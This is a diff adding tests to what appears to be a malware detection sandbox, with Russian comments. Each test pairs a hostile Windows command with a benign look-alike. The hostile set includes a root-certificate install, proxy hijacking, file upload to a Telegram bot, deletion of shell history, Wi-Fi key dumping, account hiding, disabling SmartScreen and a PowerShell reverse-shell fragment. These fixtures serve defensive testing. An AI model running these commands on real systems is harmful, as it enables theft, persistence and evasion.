@@ -457,6 +457,63 @@ def review_tests():
     check("зацикленный документ не съедает память", time.time() - t0 < 3)
 
 
+def fresh_tests():
+    """Приёмы, добавленные 26.12: у каждого есть опасный пример и похожий обычный."""
+    def cmd(c, f=J.judge_command):
+        k = J.Case()
+        f(k, c)
+        return set(k.acts)
+    for code, bad, good in (
+            ("ROOT_CERT", "certutil -addstore -f Root C:\\Temp\\ca.cer", "certutil -hashfile a.iso SHA256"),
+            ("PROXY", "reg add \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\" /v AutoConfigURL /d http://a.example/p.pac /f",
+             "reg add \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\" /v ProxyServer /d 127.0.0.1:8888 /f"),
+            ("BROWSER_SPY", "chrome.exe --remote-debugging-port=9222 --user-data-dir=\"C:\\Users\\a\\AppData\\Local\\Google\\Chrome\\User Data\"", "chrome.exe --remote-debugging-port=9222 --user-data-dir=C:\\dev\\profile"),
+            ("SAFE_MODE", "bcdedit /set {current} safeboot minimal", "bcdedit /enum"),
+            ("TUNNEL", "ngrok tcp 3389", "ngrok version"),
+            ("UPLOAD", "curl -F document=@C:\\a.zip https://api.telegram.org/bot1/sendDocument", "curl -F file=@a.zip https://intranet.example/upload"),
+            ("TRACES", "del %APPDATA%\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt", "del C:\\build\\history.txt"),
+            ("WIFI", "netsh wlan show profile name=home key=clear", "netsh wlan show profiles"),
+            ("LOL_RUN", "regasm.exe /U C:\\Users\\a\\AppData\\Local\\Temp\\x.dll", "regasm.exe C:\\Program Files\\App\\x.dll"),
+            ("HIDE_USER", "reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\SpecialAccounts\\UserList\" /v help /t REG_DWORD /d 0 /f", "net user"),
+            ("LOCKS", "reg add HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\System /v EnableSmartScreen /t REG_DWORD /d 0 /f", "reg add HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\System /v EnableSmartScreen /t REG_DWORD /d 1 /f")):
+        check("приём " + code, code in cmd(bad), cmd(bad))
+        check("обычная команда вместо " + code, code not in cmd(good), cmd(good))
+    W = J.rules.whole
+    check("обратное соединение", W("$c = New-Object Net.Sockets.TCPClient('a',1)\n$s=$c.GetStream()\niex $d") == [("REMOTE", "обратное соединение")])
+    check("просто проверка порта", not W("$c = New-Object Net.Sockets.TcpClient\n$c.Connect('a',80)"))
+    check("примечания не считаются", not W("# iex\n$c = New-Object Net.Sockets.TCPClient('a',1)\n$s=$c.GetStream()"))
+    docs = [("read", "c:\\d\\" + x) for x in ("a.docx", "b.jpg", "c.pdf")]
+    send = ("net_send", 500)
+    check("документы ушли в интернет", "DOC_SEND" in level(*docs, send)[1])
+    check("сначала отправка, потом чтение", "DOC_SEND" not in level(send, *docs)[1])
+    check("подписанная программа отправляет документы", "DOC_SEND" not in level(*docs, send, trusted=True)[1])
+    check("пароли и отправка — опасно", level(("read", "c:\\u\\login data"), send)[0] == "threat")
+    check("прочёл пароли, но не отправил", level(("read", "c:\\u\\login data"))[0] == "suspicious")
+    check("пароли ушли в интернет", level(("read", "c:\\u\\login data"), ("leak", "c:\\u\\login data"))[0] == "threat")
+    import polygon_worker as PW
+    root = tempfile.mkdtemp()
+    os.makedirs(os.path.join(root, "filesys", "c", "u"))
+    secret = os.urandom(3000)
+    with open(os.path.join(root, "filesys", "c", "u", "wallet.dat"), "wb") as f:
+        f.write(secret)
+    for how, data, want in (("прямо", b"x" * 7 + secret, True), ("в Base64", b"data=" + base64.b64encode(b"ab" + secret) + b"&", True), ("другое", os.urandom(3000), False)):
+        w = PW.Watch.__new__(PW.Watch)
+        seen = []
+        w.job, w.marks, w.tail, w.key, w.note = {"root": root}, {}, b"", -1, lambda *a: seen.append(a)
+        w.mark("C:\\u\\wallet.dat")
+        for i in range(0, len(data), 700):                 # по частям
+            w.leaving(data[i:i + 700])
+        check("наблюдатель узнаёт украденное: " + how, any(x[0] == "leak" for x in seen) == want, seen[:2])
+    shutil.rmtree(root)
+    check("документ ушёл в интернет", level(("leak", "c:\\d\\a.docx"))[0] == "suspicious")
+    check("снимок экрана и отправка", "SCREEN" in level(("screenshot",), send)[1])
+    check("снимок экрана без отправки", level(("screenshot",))[0] == "clean")
+    check("тайные права через COM", "UAC_SKIP" in level(("moniker", "Elevation:Administrator!new:{1}"))[1])
+    c = pc.catalog()
+    check("каталог компонентов Windows находится", c is None or (c.lower().endswith(".clb") and os.path.getsize(c) > 0), c)
+    check("список адресов Windows", "HOSTS" in level(("write_open", "C:\\Windows\\System32\\drivers\\etc\\hosts", 2))[1])
+
+
 def kit_tests():
     """Набор для кражи и код на Python внутри программы. Адреса и имена собраны из кусков: готовых строк в проекте нет."""
     import base64
@@ -528,6 +585,33 @@ def rule_tests():
         check(f"правила молчат: {name}", not codes(text), str(codes(text)))
 
 
+LIVE = {
+    ".js": """function t(n, f) { try { WScript.Echo(n + "=" + f()); } catch (e) { WScript.Echo(n + "!" + e.number); } }
+t("hello", function () { return 1; });
+t("web", function () { var x = new ActiveXObject("MSXML2.XMLHTTP"); x.open("GET", "http://example.com/a.txt", false); x.send(); return x.status; });
+t("winhttp", function () { var x = new ActiveXObject("WinHttp.WinHttpRequest.5.1"); x.open("GET", "http://example.com/c.txt", false); x.send(); return x.status; });
+t("stream", function () { var x = new ActiveXObject("ADODB.Stream"); x.Type = 2; x.Open(); x.WriteText("x"); return x.Size; });
+""", ".vbs": """WScript.Echo "hello=" & CreateObject("Scripting.FileSystemObject").FolderExists("C:\\Windows")
+""", ".bat": "@echo hello=%USERNAME%\r\n"}
+
+
+def live():
+    """Обычные безвредные скрипты и правда выполняются внутри. Молчаливая поломка здесь выглядела бы как «плохого не увидел»."""
+    os.environ["POLYGON_DEBUG"] = "1"                      # иначе вывод скрипта не сохраняется
+    d = tempfile.mkdtemp()
+    for ext, text in LIVE.items():
+        f = os.path.join(d, "t" + ext)
+        with open(f, "w", encoding="ascii", newline="") as h:
+            h.write(text)
+        r = P.run(f, "t" + ext, "script", 60)[0]
+        said = str(r.get("say", ""))
+        want = {".js": ("hello=1", "web=200", "winhttp=200", "stream="), ".vbs": ("hello=True",), ".bat": ("hello=" + pc.USER,)}[ext]
+        check("скрипт выполняется внутри: " + ext, all(w in said for w in want), said[:300] or r.get("stop"))
+        got = {e[1] for e in r["events"]}
+        check("обычный скрипт не вызывает тревоги: " + ext, not got & {"dpapi", "remote_write", "leak", "critical"}, got)
+    shutil.rmtree(d)
+
+
 def sims(folder):
     for name, want in SIMS.items():
         L = []
@@ -541,6 +625,9 @@ if __name__ == "__main__":
     script_tests()
     inside_tests()
     rule_tests()
+    fresh_tests()
+    if "--live" in sys.argv:
+        live()
     kit_tests()
     review_tests()
     speed_tests()
